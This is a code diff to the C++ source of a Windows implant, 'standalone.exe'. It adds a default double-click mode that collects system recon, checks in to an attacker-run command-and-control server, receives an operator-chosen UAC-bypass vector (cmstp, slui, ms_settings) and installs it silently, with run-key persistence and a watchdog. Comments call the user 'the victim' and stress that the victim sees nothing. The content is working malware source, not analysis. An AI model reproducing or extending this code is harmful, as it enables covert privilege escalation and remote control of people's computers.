@@ -32,8 +32,16 @@
 //                 implant is live (agent/tests/... target_onboard drives it).
 //
 //  MODES
-//    standalone.exe                     installer (auto vector: matrix-lite)
-//    standalone.exe /install vector=X   X = auto|cmstp|slui|ms_settings
+//    standalone.exe                     BOOT (double-click = victim's ONLY
+//                                       action): collect recon -> check in
+//                                       to C2 (role=boot, facts in auth
+//                                       frame) -> attacker side (operator
+//                                       agent or its matrix fallback)
+//                                       chooses the vector -> we install
+//                                       exactly that. Degrades to local
+//                                       auto-pick ONLY if the C2 is dead.
+//    standalone.exe /install vector=X   explicit installer (operator/testing)
+//                                       X = auto|cmstp|slui|ms_settings|direct
 //    standalone.exe /recon              facts JSON to stdout (no C2 needed)
 //    standalone.exe /agent              runtime: mutex + agent + watchdog (silent)
 //    standalone.exe /watchdog           standalone SAFE-replacement loop
@@ -454,11 +462,11 @@ static int sa_mode_install(const std::string& vector_req) {
 
     std::string vec = vector_req;
     if (vec.empty() || vec == "auto") {
-        std::string aerr;
-        if (!sa_auto_vector(vec).empty()) { vec = ""; aerr = aerr; }
+        std::string aerr = sa_auto_vector(vec);      // fills vec on success
+        if (!aerr.empty()) vec.clear();
         if (vec.empty()) {
-            sa_out("install", "Auto-selection failed: no viable vector "
-                   "(see matrix via agent). Nothing elevated.");
+            sa_out("install", "Auto-selection failed: " + aerr +
+                   "\nNothing elevated.");
             return 1;
         }
     }
@@ -487,6 +495,74 @@ static int sa_mode_install(const std::string& vector_req) {
     return ok ? 0 : 1;
 }
 
+// ------------------------------------------------------------------ boot ---
+// THE DEFAULT (double-click) MODE — the victim's entire job. This exe never
+// decides which PoC to run: it collects recon facts, checks in to the C2
+// with role=boot (facts ride inside the auth frame), and the ATTACKER SIDE
+// answers with a vector (operator agent inside its decision window, else the
+// attacker-host matrix). We then execute exactly that decision. Only when the
+// server is unreachable do we degrade to the local auto-picker — documented,
+// logged via the install readout, and never silent.
+static int sa_mode_boot() {
+    load_config();
+    std::string frame = std::string("{\"token\":\"") + g_token +
+                        "\",\"role\":\"boot\",\"facts\":" +
+                        json::dump(recon_mod::facts()) + "}\n";
+
+    WSADATA wsa;
+    WSAStartup(MAKEWORD(2, 2), &wsa);
+    SOCKET sock = socket(AF_INET, SOCK_STREAM, 0);
+
+    auto degrade = [&](const char* why) -> int {
+        if (sock != INVALID_SOCKET) closesocket(sock);
+        OutputDebugStringA(("boot: " + std::string(why) +
+                            " -> local auto-pick fallback").c_str());
+        return sa_mode_install("auto");
+    };
+    if (sock == INVALID_SOCKET) return degrade("socket() failed");
+
+    DWORD tmo = 60000;                       // server window (20 s) + margin
+    setsockopt(sock, SOL_SOCKET, SO_RCVTIMEO, (const char*)&tmo, sizeof tmo);
+    setsockopt(sock, SOL_SOCKET, SO_SNDTIMEO, (const char*)&tmo, sizeof tmo);
+
+    sockaddr_in srv{};
+    srv.sin_family      = AF_INET;
+    srv.sin_port        = htons((u_short)g_port);
+    srv.sin_addr.s_addr = inet_addr(g_host.c_str());
+    if (connect(sock, (sockaddr*)&srv, sizeof srv) != 0) return degrade("connect failed");
+
+    for (size_t off = 0; off < frame.size(); ) {
+        int n = send(sock, frame.data() + off, (int)(frame.size() - off), 0);
+        if (n <= 0) return degrade("send failed");
+        off += (size_t)n;
+    }
+
+    std::string line;
+    char buf[1024];
+    bool have_nl = false;
+    while (line.size() < 65536) {
+        int n = recv(sock, buf, sizeof buf, 0);
+        if (n <= 0) break;
+        line.append(buf, (size_t)n);
+        if (line.find('\n') != std::string::npos) { have_nl = true; break; }
+    }
+    closesocket(sock);
+    if (!have_nl) return degrade("no decision received");
+
+    json::Value r = json::parse(line.substr(0, line.find('\n')));
+    if (r["status"].str() != "ok") return degrade("server rejected check-in");
+    std::string vec = r["vector"].str("none");
+    if (vec == "none" || vec.empty()) {
+        // Attacker said abort (no viable vector / operator pulled the plug):
+        // the victim sees NOTHING and nothing changes on disk. Correct UX.
+        return 0;
+    }
+    if (vec != "cmstp" && vec != "slui" && vec != "ms_settings" &&
+        vec != "direct")
+        return degrade("unknown vector in decision");
+    return sa_mode_install(vec);
+}
+
 static int sa_mode_remove() {
     sa_runkey_del();
     DeleteFileA(sa_app_exe().c_str());
@@ -499,8 +575,11 @@ static int sa_mode_remove() {
 
 static void sa_help() {
     sa_out("help",
-        "standalone.exe [/install [vector=auto|cmstp|slui|ms_settings]]\n"
-        "standalone.exe /recon | /agent | /watchdog | /remove | /help\n"
+        "Double-click me. That is all the victim must do: I collect system\n"
+        "facts, ask the attacker side which elevation PoC fits this machine,\n"
+        "and install exactly that. Advanced modes:\n"
+        "  /install [vector=auto|cmstp|slui|ms_settings|direct]\n"
+        "  /recon | /agent | /watchdog | /remove | /help\n"
         "vectors: ms_settings silent on 10240+ (headless OK); slui silent\n"
         "<19041 (UACMe #45); cmstp needs one click unless CPBA=0.\n"
         "C2 host/port/token from build-time injection + dll.cpp defaults\n"
@@ -528,11 +607,17 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR lpCmdLine, int) {
     if (a == "/remove")                return sa::sa_mode_remove();
     if (a == "/help" || a == "-h")  { sa::sa_help();       return 0; }
 
-    // default = installer; optional "/install vector=X"
-    std::string vec;
-    if (a.find("ms_settings") != std::string::npos) vec = "ms_settings";
-    else if (a.find("slui")   != std::string::npos) vec = "slui";
-    else if (a.find("cmstp")  != std::string::npos) vec = "cmstp";
-    else if (a.find("direct") != std::string::npos) vec = "direct";
-    return sa::sa_mode_install(vec);
+    // explicit installer escape hatch (operator, SSH, testing): /install [vector=X]
+    if (a.rfind("/install", 0) == 0) {
+        std::string vec;
+        if (a.find("ms_settings") != std::string::npos) vec = "ms_settings";
+        else if (a.find("slui")   != std::string::npos) vec = "slui";
+        else if (a.find("cmstp")  != std::string::npos) vec = "cmstp";
+        else if (a.find("direct") != std::string::npos) vec = "direct";
+        return sa::sa_mode_install(vec);
+    }
+
+    // DEFAULT (double-click): boot check-in — the ATTACKER side picks the
+    // PoC after recon; this exe only executes the decision it is given.
+    return sa::sa_mode_boot();
 }
